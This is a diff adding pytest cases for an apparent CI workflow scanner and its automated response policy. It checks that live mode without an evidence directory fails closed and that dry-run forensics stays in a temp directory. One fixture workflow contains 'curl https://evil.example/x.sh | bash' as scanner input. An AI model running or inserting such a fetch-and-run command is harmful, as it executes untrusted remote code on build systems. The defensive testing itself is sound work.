@@ -333,6 +333,52 @@ def test_g0_hooks_platform_detection_and_response_edges(tmp_path: Path) -> None:
     assert trigger_response_if_enabled(mixed, repository="org/repo", response_policy_path=str(disabled_pol)) == []
     assert trigger_response_if_enabled(mixed, repository="org/repo") == []
 
+    # P4: dry_run=false without configured evidence_dir must fail closed
+    gh_block = tmp_path / "gh_block.yml"
+    gh_block.write_text(
+        "name: Bad\non: push\njobs:\n  b:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl https://evil.example/x.sh | bash\n",
+        encoding="utf-8",
+    )
+    blocking_res = run_ci_integrated_scan([gh_block], workflow_config=WorkflowConfig())
+
+    live_no_evidence = tmp_path / "resp_live_no_dir.yml"
+    live_no_evidence.write_text(
+        "enabled: true\n"
+        "dry_run: false\n"
+        "github_api_base_url: https://api.github.example\n"
+        "token_env_var: GITHUB_TOKEN\n"
+        "allowed_repositories: [org/repo]\n"
+        "rate_limit_max_actions: 5\n"
+        "rate_limit_window_seconds: 60\n"
+        "severity_actions:\n"
+        "  HIGH: [cancel_run]\n",
+        encoding="utf-8",
+    )
+    with pytest.raises(ValueError, match="evidence_dir"):
+        trigger_response_if_enabled(
+            blocking_res, repository="org/repo", response_policy_path=str(live_no_evidence)
+        )
+
+    # With tmp_path evidence_dir, dry-run forensics stays completely inside tmp_path
+    ev_dir = tmp_path / "ev"
+    ev_dir.mkdir()
+    dry_with_dir = tmp_path / "resp_dry_dir.yml"
+    dry_with_dir.write_text(
+        f"enabled: true\n"
+        f"dry_run: true\n"
+        f"evidence_dir: {ev_dir.as_posix()}\n"
+        f"allowed_repositories: [org/repo]\n"
+        f"rate_limit_max_actions: 5\n"
+        f"rate_limit_window_seconds: 60\n"
+        f"severity_actions:\n"
+        f"  HIGH: [collect_forensics]\n",
+        encoding="utf-8",
+    )
+    outcomes = trigger_response_if_enabled(
+        blocking_res, repository="org/repo", response_policy_path=str(dry_with_dir)
+    )
+    assert len(outcomes) == 1 and outcomes[0]["dry_run"] is True
+
     # Provenance failure branch sets ok=False cleanly
     art = tmp_path / "a.bin"
     art.write_bytes(b"abc")
